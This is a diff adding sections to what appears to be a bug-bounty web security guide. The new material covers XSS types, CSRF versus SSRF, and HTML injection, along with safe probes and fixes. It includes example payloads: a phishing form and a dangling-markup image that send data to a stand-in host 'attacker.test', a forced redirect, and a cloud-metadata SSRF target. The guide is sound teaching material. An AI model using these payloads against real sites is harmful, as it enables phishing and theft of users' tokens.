@@ -8,6 +8,18 @@ Client-side vulnerabilities attack **your target's users** directly inside their
 
 Do not start by pasting `<script>alert(1)</script>`. Start by injecting a **harmless canary** like `bfg7x9"'<>()` and inspecting *exactly where and how* it appears inside the **raw HTTP response** (not just DevTools Elements, which shows post-parsed DOM!).
 
+### Reflected, Stored & DOM-Based XSS at a Glance
+
+Before picking a payload, identify **which type of XSS** you are testing — it changes *how* it triggers and *how severe* the impact is:
+
+| XSS Type | Where It Lives | How It Triggers & Example | Burp Tool |
+| :--- | :--- | :--- | :--- |
+| **Reflected** | In the current HTTP request, echoed back in one response | Victim clicks a crafted link — e.g. `/search?q=<svg/onload=alert(1)>` | Proxy + **Repeater** |
+| **Stored** | Saved in the DB, file, or log; served to everyone | Victim visits the page normally — e.g. comment or admin ticket (**Blind XSS**) | Proxy + **Repeater** / OAST |
+| **DOM-Based** | Stays in the browser: JS **Source → Sink** | Victim loads a URL (`?q=` / `#hash`) — e.g. `el.innerHTML = location.hash` | Browser + **DOM Invader** |
+
+> **Severity tip:** Stored XSS hitting every user (or admins) is usually **High/Critical**; Reflected XSS requiring a victim to click a link is typically **Medium/High**; *Self-XSS* (only triggers in your own browser with no way to deliver it to a victim) is normally **out of scope / Informational** unless chained with CSRF or login bugs.
+
 ### Context-Aware Breakout Matrix
 
 | Reflection Context | Example Output | Clean Breakout Probe |
@@ -62,7 +74,7 @@ Never give up when you find XSS and hit a `Content-Security-Policy` header. Anal
 
 ## 6.3 Cross-Site Request Forgery (CSRF) & `SameSite` Realities
 
-CSRF tricks an authenticated victim's browser into sending an unwanted state-changing request.
+CSRF *(sometimes casually called "client-side request forgery" because it is triggered from the victim's browser rather than the server)* tricks an authenticated victim's browser into sending an unwanted state-changing request automatically — riding along with their saved session cookies. *(Contrast this with **SSRF** in Module 7, where the **server** is tricked into making the request.)*
 
 ### Why `SameSite=Lax` Is NOT Always Enough
 - **`SameSite=Lax`** (modern browser default when unspecified) still attaches cookies on **top-level `GET` navigations**! If a server changes state on `GET /api/delete?id=5` (or accepts method-override `? _method=DELETE`), `SameSite=Lax` offers zero protection.
@@ -281,6 +293,34 @@ window.addEventListener('message', (e) => {
   handleAction(e.data);
 });
 ```
+
+---
+
+## 6.10 HTML Injection (And How It Differs From XSS)
+
+**HTML Injection** happens when untrusted input is rendered directly as raw HTML tags — without necessarily allowing JavaScript execution (for example, because a strict CSP or sanitizer strips `<script>` and `on*=` event handlers).
+
+### HTML Injection vs XSS
+- **XSS:** Lets you run arbitrary **JavaScript** inside the victim's browser (steal tokens, call APIs as the victim, rewrite anything dynamically).
+- **HTML Injection:** Lets you inject **markup** (`<h1>`, `<a>`, `<form>`, `<style>`, `<img>`, `<meta>`). You can't run JS directly, yet you can still cause serious real-world harm!
+
+### Real-World Risks (Why Programs Still Pay for It)
+1. **Convincing Phishing Inside the Trusted Domain:** Inject a fake login box (`<form action="https://attacker.test/steal">...</form>`) directly inside a trusted page's URL. The browser's padlock and domain look 100% legitimate!
+2. **Dangling Markup Exfiltration:** Inject an unclosed tag like `<img src='https://attacker.test/log?` to swallow subsequent HTML (including hidden CSRF tokens or private text) up to the next quote character and send it off-site.
+3. **Forced Redirects:** Inject `<meta http-equiv="refresh" content="0;url=https://attacker.test">` to bounce users to a malicious site without JS.
+4. **Content Spoofing / Defacement:** Alter displayed prices, bank details, or official announcements on a customer-facing page.
+5. **Email & PDF Template Abuse:** Injecting HTML inside invoices, welcome emails, or server-rendered PDFs (note: inside headless PDF renderers, HTML injection can escalate straight into **SSRF** via `<iframe>` or `<img src="http://169.254.169.254/...">`!).
+
+### Safe Testing Probes (No Scary Payloads Needed)
+In Burp Repeater, test simple non-executing markup first:
+- `<h1>HTMLTEST</h1>` or `<b>HTMLTEST</b>` — check if the text renders **large or bold** in the browser instead of literally showing `<b>`.
+- `<a href="https://example.com">test</a>` — confirms link injection.
+- Check the **raw HTTP response**: if your `<` and `>` came back unencoded (not `&lt;` / `&gt;`), HTML injection is confirmed!
+
+### How to Fix HTML Injection
+- **Context-aware HTML encoding** (`<` → `&lt;`, `>` → `&gt;`, `"` → `&quot;`, `'` → `&#39;`, `&` → `&amp;`) before rendering untrusted data.
+- In modern frontend frameworks, avoid `innerHTML`, `dangerouslySetInnerHTML`, and `v-html`; render plain text (`textContent` / default JSX `{value}`).
+- If users *must* submit rich text, use a strict maintained sanitizer like **DOMPurify** with a minimal tag allowlist — and never build your own regex sanitizer!
 
 ---
 
